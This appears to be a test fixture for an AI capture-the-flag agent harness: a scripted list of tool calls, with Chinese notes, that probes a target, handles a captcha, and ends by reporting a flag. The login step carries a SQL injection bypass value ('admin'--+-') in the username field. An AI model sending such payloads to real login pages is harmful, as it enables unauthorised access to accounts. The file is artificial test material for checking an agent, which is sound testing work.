@@ -1,0 +1,54 @@
+[
+{
+"note": "开局探针（保留默认第一发，e2e 的 17 项自检要它）",
+"tool": "entry_probe",
+"args": {
+"url": "{target}"
+}
+},
+{
+"note": "撞到图形码（JSON base64 字段里那张图）：应当出现 captcha-hint 指路",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "{target}/captcha"
+}
+},
+{
+"note": "照做：用仓库里的现成工具",
+"tool": "run_cmd",
+"args": {
+"command": "python3 tools/captcha.py --help || true"
+}
+},
+{
+"note": "再撞一次图形码（同一轮第二次）",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "{target}/captcha"
+}
+},
+{
+"note": "手搓那套（只为了造读数，不建议真这么干）",
+"tool": "run_cmd",
+"args": {
+"command": "python3 -c \"from PIL import Image; print('x')\" 2>/dev/null || echo 'PIL 不在'"
+}
+},
+{
+"note": "打登录口拿旗",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "{target}/login?username=admin'--+-&password=x"
+}
+},
+{
+"tool": "report_flag",
+"args": {
+"flag": "{flag}",
+"evidence": "登录口 SQL 注入后响应体里的 flag"
+}
+}
+]
